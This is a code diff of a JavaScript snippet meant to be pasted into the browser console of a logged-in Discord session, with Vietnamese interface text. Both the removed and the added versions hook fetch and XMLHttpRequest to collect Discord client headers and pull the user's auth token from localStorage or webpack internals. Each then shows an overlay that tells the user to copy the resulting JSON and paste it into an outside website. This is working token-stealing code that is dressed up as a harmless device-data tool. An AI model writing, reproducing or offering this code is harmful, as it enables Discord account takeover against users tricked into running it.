@@ -1,88 +1,11 @@
-(async () => {
-  const WAIT = 10000, T0 = Date.now(), got = {};
-  const KEYS = ['x-super-properties','x-installation-id','x-discord-locale','x-discord-timezone','x-debug-options','accept-language','user-agent'];
-  const grab = (k, v) => { if (v && KEYS.indexOf(k) >= 0) got[k] = String(v); };
-  const of = window.fetch;
-  window.fetch = function () {
-    try {
-      const a = arguments[0], b = arguments[1] || {};
-      const h = b.headers || (a && a.headers);
-      if (h) {
-        if (typeof h.forEach === 'function') h.forEach((v, k) => grab(String(k).toLowerCase(), v));
-        else Object.keys(h).forEach(k => grab(String(k).toLowerCase(), h[k]));
-      }
-    } catch (e) {}
-    return of.apply(this, arguments);
-  };
-  const os = XMLHttpRequest.prototype.setRequestHeader;
-  XMLHttpRequest.prototype.setRequestHeader = function (k, v) {
-    try { grab(String(k).toLowerCase(), v); } catch (e) {}
-    return os.apply(this, arguments);
-  };
-  function tok() {
-    try {
-      const t = JSON.parse(localStorage.token);
-      if (typeof t === 'string' && t.split('.').length === 3) return t;
-    } catch (e) {}
-    try {
-      let out = null;
-      const c = window.webpackChunkdiscord_app;
-      if (c) {
-        c.push([['dqa_probe'], {}, (e) => {
-          const m = [];
-          for (const k in e.c) m.push(e.c[k]);
-          const f = m.find(x => x && x.exports && x.exports.default && typeof x.exports.default.getToken === 'function');
-          if (f) out = f.exports.default.getToken();
-        }]);
-      }
-      if (typeof out === 'string' && out.split('.').length === 3) return out;
-    } catch (e) {}
-    return null;
-  }
-  const ok = () => got['x-super-properties'] && got['x-installation-id'] && tok();
-  while (!ok() && Date.now() - T0 < WAIT) await new Promise(r => setTimeout(r, 700));
-
-  const t = tok();
-  const j = {
-    t: t,
-    ua: got['user-agent'] || navigator.userAgent,
-    al: got['accept-language'] || null,
-    l: got['x-discord-locale'] || null,
-    tz: got['x-discord-timezone'] || null,
-    sp: got['x-super-properties'] || null,
-    ii: got['x-installation-id'] || null,
-    dbg: got['x-debug-options'] || null
-  };
-  const miss = [];
-  if (!j.t) miss.push('token');
-  if (!j.sp) miss.push('x-super-properties');
-  if (!j.ii) miss.push('x-installation-id');
-
-  document.getElementById('dqa-ovl')?.remove();
-  const ovl = document.createElement('div');
-  ovl.id = 'dqa-ovl';
-  ovl.style.cssText = 'position:fixed;z-index:2147483647;right:16px;bottom:16px;width:min(460px,92vw);background:#0d1017;color:#e9ebf2;border:1px solid #2a3145;border-radius:14px;box-shadow:0 18px 50px rgba(0,0,0,.55);font:13px/1.45 system-ui,sans-serif;padding:14px';
-  const kb = Math.round(JSON.stringify(j).length / 1024 * 10) / 10;
-  ovl.innerHTML = '<div style="font-weight:700;margin-bottom:6px">Dữ liệu thiết bị Discord</div>' +
-    '<div style="color:' + (miss.length ? '#f5c451' : '#3dd68c') + ';margin-bottom:8px">' +
-    (miss.length ? 'Thiếu: ' + miss.join(', ') + ' — bấm sang một kênh khác trong Discord rồi chạy lại lệnh.' : 'Đã lấy xong (' + kb + 'KB). Bấm Sao chép rồi dán vào ô của web.') +
-    '</div>' +
-    '<textarea readonly style="width:100%;height:92px;background:#070910;color:#9fb3d1;border:1px solid #232a3c;border-radius:8px;padding:8px;font:11px/1.4 ui-monospace,monospace;resize:vertical"></textarea>' +
-    '<div style="display:flex;gap:8px;margin-top:10px">' +
-    '<button id="dqa-cp" style="flex:1;background:linear-gradient(135deg,#5865f2,#8b5cf6);color:#fff;border:0;border-radius:9px;padding:10px;font-weight:700;cursor:pointer">Sao chép</button>' +
-    '<button id="dqa-cl" style="background:#1a1f2b;color:#c3cbdd;border:1px solid #2a3145;border-radius:9px;padding:10px 14px;cursor:pointer">Đóng</button>' +
-    '</div>' +
-    '<div style="color:#6f7893;margin-top:8px;font-size:11px">Không có x-fingerprint: Discord đã bỏ header này nên không cần lấy.</div>';
-  document.body.appendChild(ovl);
-  const ta = ovl.querySelector('textarea');
-  ta.value = JSON.stringify(j);
-  ovl.querySelector('#dqa-cl').onclick = () => ovl.remove();
-  ovl.querySelector('#dqa-cp').onclick = async () => {
-    const b = ovl.querySelector('#dqa-cp');
-    try { await navigator.clipboard.writeText(ta.value); }
-    catch (e) { ta.focus(); ta.select(); document.execCommand('copy'); }
-    b.textContent = 'Đã sao chép';
-    b.style.background = '#1f8a5b';
-    setTimeout(() => { b.textContent = 'Sao chép'; b.style.background = 'linear-gradient(135deg,#5865f2,#8b5cf6)'; }, 1800);
-  };
-})();
+(async()=>{const W=1e4,T=Date.now(),G={},K=['x-super-properties','x-installation-id','x-discord-locale','x-discord-timezone','x-debug-options','accept-language'],F=(k,v)=>v&&K.includes(k)&&(G[k]=v),of=fetch,os=XMLHttpRequest.prototype.setRequestHeader;
+fetch=function(a,b){try{const h=(b&&b.headers)||(a&&a.headers);h&&(h.forEach?h.forEach((v,k)=>F(''+k.toLowerCase(),v)):Object.keys(h).forEach(k=>F(''+k.toLowerCase(),h[k])))}catch(e){}return of.apply(this,arguments)};
+XMLHttpRequest.prototype.setRequestHeader=function(k,v){try{F(''+k.toLowerCase(),v)}catch(e){}return os.apply(this,arguments)};
+const tk=()=>{try{const t=JSON.parse(localStorage.token);if((''+t).split('.').length==3)return t}catch(e){}try{let o=null;webpackChunkdiscord_app&&webpackChunkdiscord_app.push([['x'],{},e=>{for(const k in e.c){const m=e.c[k];m&&m.exports&&m.exports.default&&m.exports.default.getToken&&(o=m.exports.default.getToken())}}]);if(o&&(''+o).split('.').length==3)return o}catch(e){}return null};
+while((!G['x-super-properties']||!G['x-installation-id']||!tk())&&Date.now()-T<W)await new Promise(r=>setTimeout(r,700));
+const j={t:tk(),al:G['accept-language'],l:G['x-discord-locale'],tz:G['x-discord-timezone'],sp:G['x-super-properties'],ii:G['x-installation-id'],dbg:G['x-debug-options']},s=JSON.stringify(j);
+const d=document.createElement('div');d.innerHTML='<div style="position:fixed;inset:0;background:#07051ae8;z-index:2147483647;display:grid;place-items:center;padding:14px;font:14px Inter,system-ui"><div style="width:min(560px,94vw);background:#130e37;border:1px solid #9855ff66;border-radius:18px;padding:16px;color:#f7f3ff"><b style="font-size:15px">Khối JSON Console</b><div style="color:#aaa2ca;font-size:12px;margin:5px 0 9px">Bấm Sao chép rồi dán vào web.</div><textarea readonly style="width:100%;height:118px;background:#080720;color:#cbb8ff;border:1px solid #7654bd;border-radius:10px;padding:9px;font:11px monospace"></textarea><div style="display:flex;gap:8px;margin-top:10px"><button id="dqac" style="flex:1;border:0;border-radius:11px;padding:11px;background:linear-gradient(100deg,#913dff,#4a43dc);color:#fff;font-weight:800;cursor:pointer">Sao chép</button><button id="dqax" style="border:1px solid #9855ff66;background:#17113b;color:#ddd;border-radius:11px;padding:11px 14px;cursor:pointer">Đóng</button></div></div></div>';
+document.body.appendChild(d);
+const ta=d.querySelector('textarea'),b=d.querySelector('#dqac');ta.value=s;
+b.onclick=async()=>{try{await navigator.clipboard.writeText(s)}catch(e){ta.select();document.execCommand('copy')}b.textContent='Đã sao chép ✓'};
+d.querySelector('#dqax').onclick=()=>d.remove()})();
